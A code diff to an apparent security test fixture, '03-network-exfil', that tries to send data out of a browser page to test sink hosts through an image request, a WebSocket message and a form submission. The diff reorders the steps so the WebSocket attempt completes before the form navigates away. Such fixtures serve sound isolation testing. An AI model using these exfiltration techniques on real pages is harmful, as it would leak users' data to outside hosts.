@@ -28,14 +28,28 @@
           var img = new Image();
           img.src = sinkHttp + "/js-img-exfil";
         } catch (_) {}
+        // Submitting leaves the page and would cancel a WebSocket still connecting,
+        // so the form goes last: once the socket opened or failed, or was refused.
+        var submitted = false;
+        var submitForm = function () {
+          if (submitted) return;
+          submitted = true;
+          try {
+            var form = document.getElementById("exfil-form");
+            if (form) form.submit();
+          } catch (_) {}
+        };
         try {
           var ws = new WebSocket(sinkWs + "/ws-exfil");
-          ws.onopen = function () { try { ws.send("leak"); } catch (_) {} };
-        } catch (_) {}
-        try {
-          var form = document.getElementById("exfil-form");
-          if (form) form.submit();
-        } catch (_) {}
+          ws.onopen = function () {
+            try { ws.send("leak"); } catch (_) {}
+            submitForm();
+          };
+          ws.onerror = submitForm;
+          setTimeout(submitForm, 400);
+        } catch (_) {
+          submitForm();
+        }
         window.__attackResult = { name: "03-network-exfil", attempted: true };
         document.documentElement.dataset.attackDone = "1";
       })();
